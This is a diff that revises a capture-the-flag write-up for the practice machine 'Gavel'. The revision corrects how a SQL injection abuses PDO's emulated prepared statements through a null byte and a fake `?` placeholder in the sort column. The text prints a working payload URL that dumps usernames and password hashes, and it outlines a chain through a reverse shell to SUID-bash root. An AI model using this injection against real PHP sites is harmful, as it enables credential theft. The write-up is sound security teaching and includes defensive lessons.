@@ -22,7 +22,7 @@ chain: [".git leak", "SQLi", "Rule engine RCE", "Auction daemon", "root"]
 ## TL;DR
 
 - ffuf finds `/.git/` exposed on the web server
-- git-dumper reconstructs source → SQL injection in `inventory.php` via `user_id` parameter
+- git-dumper reconstructs source → SQL injection in `inventory.php`: `sort` lands in the query as a column name, `user_id` carries the payload
 - SQLi dumps `auctioneer` bcrypt hash → john cracks it → admin panel access
 - PHP reverse shell injected into "edit rule" field → shell as `www-data` → su to `auctioneer`
 - Root daemon reads YAML files and executes PHP `rule` field → overwrite `php.ini` to unlock `system()` → SUID bash → root
@@ -81,7 +81,7 @@ We now have the full PHP source. Never deploy `.git/` to production.
 
 ### Understanding the SQL Injection Through Source Code
 
-Now, reading through the actual PHP files (especially `inventory.php`), the vulnerability becomes crystal clear:
+The vulnerability is in `inventory.php`:
 
 ```php
 $sortItem = $_POST['sort'] ?? $_GET['sort'] ?? 'item_name';
@@ -105,13 +105,15 @@ try {
 
 By studying the code directly, you understand:
 
-- **Why `user_id` is vulnerable**: The variable is passed directly to `execute()` without being parameterized. Even though `$col` uses prepared statements, `$userId` is exposed to injection through the parameter binding.
+- **Where the hole is**: `$userId` is bound with a `?`, so on its own it's safe. `$sortItem` isn't. It gets wrapped in backticks and pasted straight into the query as a column name, before `prepare()` ever sees it. Placeholders can only protect values, not column names.
 
-- **The backtick handling**: The code tries to sanitize `$sortItem` by removing backticks (`str_replace("`", "", $sortItem)`), but this only protects the sort column, **not** the `user_id`.
+- **The backtick handling**: The code strips backticks from `$sortItem`, so we can't simply break out of the column name. But it doesn't strip a `?`, and that turns out to be enough.
 
-- **The logic flow**: Depending on the `sort` parameter, different SQL queries fire, but both are vulnerable because `$userId` ultimately gets injected into the WHERE clause without proper escaping.
+- **Why `?` matters**: By default PDO doesn't send real prepared statements to MySQL. It emulates them: PDO scans the query for `?` itself and pastes in the quoted value. If we get a `?` into the column name and PDO mistakes it for a placeholder, our `user_id` lands in the middle of the column name instead of in the `WHERE`.
 
-Now, let's hop on back to `gavel.htb` and make an account to play around with `/inventory.php`
+- **The logic flow**: `sort=quantity` takes the first branch, where nothing is pasted into the query. Any other value reaches the second branch with `$col`, and that's the vulnerable one.
+
+Back on `gavel.htb`, I made an account to test `/inventory.php`:
 
 ![Register page](/images/writeups/gavel/register-page.png)
 
@@ -131,29 +133,29 @@ The payload you'll craft looks like this:
 http://gavel.htb/inventory.php?user_id=x`+FROM+(SELECT+CONCAT(username,0x3a,password)+AS+`%27x`+from+users)y;--+-&sort=\?;--+-%00
 ```
 
-Let's break down what's happening here, piece by piece:
+The two parameters work together: `sort` plants the fake placeholder, `user_id` is what gets pasted into it. Let's break down what's happening here, piece by piece:
 
 **The Payload Anatomy:**
 
 ```
-user_id=x`
+&sort=\?;--+-%00
 ```
-We start by closing the expected identifier with a backtick. The `x`` is just a placeholder column name that we'll use later in our subquery.
+This becomes the column name, so the query PDO receives starts with ``SELECT `\?;-- -<NUL>` FROM inventory``. Normally PDO recognises everything between backticks as an identifier and ignores a `?` inside it. The null byte (`%00`) breaks that rule: PDO's scanner doesn't accept it inside an identifier, gives up on the backticks and reads the `?` as a placeholder. The `-- -` then makes PDO treat the rest of the line as a comment, including the real `?` in the `WHERE`. That leaves exactly one placeholder for exactly one value.
 
 ```
-+FROM+(SELECT+CONCAT(username,0x3a,password)+AS+%27x+from+users)y;
+user_id=x`
 ```
-Here's where the magic happens. We inject a subquery that pulls `username` and `password` from the `users` table, concatenating them with a colon (`0x3a` is the hex code for `:`). The `%27` is a URL-encoded single quote (`'`), which helps the alias work correctly within the SQL syntax. We alias this result as `'x` so it matches our structure.
+PDO pastes this value where our `?` was, wrapped in single quotes. Backticks mean nothing inside a string, so PDO doesn't escape them. MySQL, however, is still reading a column name at that point, and our backtick closes it. The column is now called `\'x`: the backslash from `sort`, the quote PDO added, and our `x`.
+
+```
++FROM+(SELECT+CONCAT(username,0x3a,password)+AS+`%27x`+from+users)y;
+```
+This is the part that does the work. We bring our own `FROM` with a subquery that pulls `username` and `password` from the `users` table, joined with a colon (`0x3a` is the hex code for `:`). The outer query asks for a column called `\'x`, so the subquery has to return one with that exact name. That's what the `%27` (`'`) is for: PDO escapes it to `\'`, and the alias becomes `\'x` too.
 
 ```
 --+-
 ```
-This is an SQL comment sequence. The `--` starts the comment, and `+-` acts as padding/spacing to ensure the comment properly terminates the rest of the original query.
-
-```
-&sort=\?;--+-%00
-```
-The sort parameter adds additional confusion to the parser. The backslash escapes the question mark, the `--+-` comments out anything trailing, and `%00` (null byte) can bypass certain parser quirks or WAF filters.
+This is an SQL comment. It hides the closing quote PDO adds and everything left of the original query.
 
 ### Why This Works
 
@@ -163,13 +165,13 @@ The original query was supposed to be:
 SELECT `item_name` FROM inventory WHERE user_id = ? ORDER BY item_name ASC
 ```
 
-But with your injection, it transforms into:
+But after PDO has filled in our value, MySQL receives this:
 
 ```sql
-SELECT x` FROM (SELECT CONCAT(username, 0x3a, password) AS 'x' FROM users) y; -- ORDER BY item_name ASC
+SELECT `\'x` FROM (SELECT CONCAT(username,0x3a,password) AS `\'x` from users)y;-- -';-- -<NUL>` FROM inventory WHERE user_id = ? ORDER BY item_name ASC
 ```
 
-The database executes your subquery, pulls credentials, and displays them in the results. The comments (`--`) safely discard the trailing `ORDER BY` clause.
+Everything after the first `-- -` is a comment. MySQL runs our subquery and the page shows the credentials as if they were inventory items.
 
 ### Executing the Attack
 
@@ -290,7 +292,7 @@ id
 ## Lessons Learned
 
 - Never expose `.git/` in production, the entire source history is recoverable with git-dumper
-- Dynamic column injection bypasses PDO prepared statements, parameterization only protects values, not identifiers
+- Prepared statements only protect values, not identifiers. Check column names against an allowlist, and turn off PDO's emulated prepares (`PDO::ATTR_EMULATE_PREPARES`)
 - "Rule engines" that execute user-controlled strings are RCE primitives; treat them accordingly
 - php.ini sandboxing is only effective if the config file itself is unwritable
 - SUID copies of `/bin/bash` are a one-step persistent root escalation, audit for them regularly
